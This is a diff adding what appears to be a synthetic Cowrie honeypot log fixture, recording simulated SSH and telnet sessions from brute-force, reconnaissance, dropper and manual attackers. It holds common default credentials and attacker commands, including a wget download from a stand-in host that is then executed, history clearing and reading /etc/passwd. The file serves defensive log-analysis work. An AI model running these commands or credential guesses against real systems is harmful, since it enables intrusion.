@@ -1,0 +1,43 @@
+{"eventid":"cowrie.session.connect","timestamp":"2025-02-01T10:00:00.000000Z","session":"sess_bruteforce_01","sensor":"node-eu-1","protocol":"ssh","src_ip":"192.0.2.10","src_port":54120,"dst_ip":"198.51.100.1","dst_port":2222}
+{"eventid":"cowrie.client.version","timestamp":"2025-02-01T10:00:00.200000Z","session":"sess_bruteforce_01","version":"SSH-2.0-libssh2_1.9.0"}
+{"eventid":"cowrie.login.failed","timestamp":"2025-02-01T10:00:00.500000Z","session":"sess_bruteforce_01","username":"root","password":"123456"}
+{"eventid":"cowrie.login.failed","timestamp":"2025-02-01T10:00:01.000000Z","session":"sess_bruteforce_01","username":"admin","password":"admin"}
+{"eventid":"cowrie.login.failed","timestamp":"2025-02-01T10:00:01.400000Z","session":"sess_bruteforce_01","username":"root","password":"password"}
+{"eventid":"cowrie.login.failed","timestamp":"2025-02-01T10:00:01.900000Z","session":"sess_bruteforce_01","username":"ubuntu","password":"ubuntu"}
+{"eventid":"cowrie.session.closed","timestamp":"2025-02-01T10:00:02.100000Z","session":"sess_bruteforce_01","duration":2.1}
+{"eventid":"cowrie.session.connect","timestamp":"2025-02-01T10:05:00.000000Z","session":"sess_scanner_01","sensor":"node-eu-1","protocol":"ssh","src_ip":"192.0.2.21","src_port":49302,"dst_ip":"198.51.100.1","dst_port":2222}
+{"eventid":"cowrie.client.version","timestamp":"2025-02-01T10:05:00.150000Z","session":"sess_scanner_01","version":"SSH-2.0-Go"}
+{"eventid":"cowrie.login.failed","timestamp":"2025-02-01T10:05:00.600000Z","session":"sess_scanner_01","username":"root","password":"toor"}
+{"eventid":"cowrie.login.success","timestamp":"2025-02-01T10:05:01.100000Z","session":"sess_scanner_01","username":"root","password":"testpass"}
+{"eventid":"cowrie.command.input","timestamp":"2025-02-01T10:05:01.500000Z","session":"sess_scanner_01","input":"uname -a"}
+{"eventid":"cowrie.command.input","timestamp":"2025-02-01T10:05:02.000000Z","session":"sess_scanner_01","input":"cat /proc/cpuinfo"}
+{"eventid":"cowrie.command.input","timestamp":"2025-02-01T10:05:02.500000Z","session":"sess_scanner_01","input":"lscpu"}
+{"eventid":"cowrie.command.input","timestamp":"2025-02-01T10:05:03.000000Z","session":"sess_scanner_01","input":"free -m"}
+{"eventid":"cowrie.command.input","timestamp":"2025-02-01T10:05:03.500000Z","session":"sess_scanner_01","input":"id"}
+{"eventid":"cowrie.session.closed","timestamp":"2025-02-01T10:05:04.200000Z","session":"sess_scanner_01","duration":4.2}
+{"eventid":"cowrie.session.connect","timestamp":"2025-02-01T10:10:00.000000Z","session":"sess_dropper_01","sensor":"node-us-2","protocol":"telnet","src_ip":"198.51.100.44","src_port":38112,"dst_ip":"198.51.100.2","dst_port":2323}
+{"eventid":"cowrie.login.success","timestamp":"2025-02-01T10:10:01.000000Z","session":"sess_dropper_01","username":"root","password":"xc3511"}
+{"eventid":"cowrie.command.input","timestamp":"2025-02-01T10:10:02.000000Z","session":"sess_dropper_01","input":"uname -m"}
+{"eventid":"cowrie.command.input","timestamp":"2025-02-01T10:10:03.000000Z","session":"sess_dropper_01","input":"cd /tmp"}
+{"eventid":"cowrie.command.input","timestamp":"2025-02-01T10:10:04.000000Z","session":"sess_dropper_01","input":"wget http://example.invalid/payload.sh -O /tmp/payload.sh"}
+{"eventid":"cowrie.session.file_download","timestamp":"2025-02-01T10:10:04.500000Z","session":"sess_dropper_01","url":"http://example.invalid/payload.sh","shasum":"0000000000000000000000000000000000000000000000000000000000000000"}
+{"eventid":"cowrie.command.input","timestamp":"2025-02-01T10:10:05.000000Z","session":"sess_dropper_01","input":"chmod +x /tmp/payload.sh"}
+{"eventid":"cowrie.command.input","timestamp":"2025-02-01T10:10:06.000000Z","session":"sess_dropper_01","input":"sh /tmp/payload.sh"}
+{"eventid":"cowrie.command.input","timestamp":"2025-02-01T10:10:07.000000Z","session":"sess_dropper_01","input":"history -c"}
+{"eventid":"cowrie.session.closed","timestamp":"2025-02-01T10:10:08.500000Z","session":"sess_dropper_01","duration":8.5}
+{"eventid":"cowrie.session.connect","timestamp":"2025-02-01T10:20:00.000000Z","session":"sess_manual_01","sensor":"node-eu-1","protocol":"ssh","src_ip":"203.0.113.77","src_port":60211,"dst_ip":"198.51.100.1","dst_port":2222}
+{"eventid":"cowrie.client.version","timestamp":"2025-02-01T10:20:00.400000Z","session":"sess_manual_01","version":"SSH-2.0-OpenSSH_8.9p1"}
+{"eventid":"cowrie.login.success","timestamp":"2025-02-01T10:20:02.000000Z","session":"sess_manual_01","username":"deploy","password":"changeme"}
+{"eventid":"cowrie.command.input","timestamp":"2025-02-01T10:20:06.000000Z","session":"sess_manual_01","input":"whoami"}
+{"eventid":"cowrie.command.input","timestamp":"2025-02-01T10:20:12.000000Z","session":"sess_manual_01","input":"ls -la"}
+{"eventid":"cowrie.command.input","timestamp":"2025-02-01T10:20:20.000000Z","session":"sess_manual_01","input":"cat /etc/passwd"}
+{"eventid":"cowrie.command.input","timestamp":"2025-02-01T10:20:28.000000Z","session":"sess_manual_01","input":"crontab -l"}
+{"eventid":"cowrie.command.input","timestamp":"2025-02-01T10:20:36.000000Z","session":"sess_manual_01","input":"nonexistent_tool --help"}
+{"eventid":"cowrie.command.failed","timestamp":"2025-02-01T10:20:36.050000Z","session":"sess_manual_01","input":"nonexistent_tool --help"}
+{"eventid":"cowrie.command.input","timestamp":"2025-02-01T10:20:42.000000Z","session":"sess_manual_01","input":"ls -la"}
+{"eventid":"cowrie.direct-tcpip.request","timestamp":"2025-02-01T10:20:46.000000Z","session":"sess_manual_01","dst_ip":"203.0.113.99","dst_port":443}
+{"eventid":"cowrie.session.closed","timestamp":"2025-02-01T10:20:50.000000Z","session":"sess_manual_01","duration":50.0}
+{"eventid":"cowrie.session.connect","timestamp":"2025-02-01T10:30:00.000000Z","session":"sess_unclosed_01","sensor":"node-ap-1","src_ip":"203.0.113.15","src_port":51234,"dst_ip":"198.51.100.3","dst_port":22}
+{"eventid":"cowrie.login.success","timestamp":"2025-02-01T10:30:01.000000Z","session":"sess_unclosed_01","username":"root","password":"root"}
+{"eventid":"cowrie.command.input","timestamp":"2025-02-01T10:30:04.000000Z","session":"sess_unclosed_01","input":"pwd"}
+{"eventid":"cowrie.command.input","timestamp":"2025-02-01T10:30:09.000000Z","session":"sess_unclosed_01","input":"ls"}
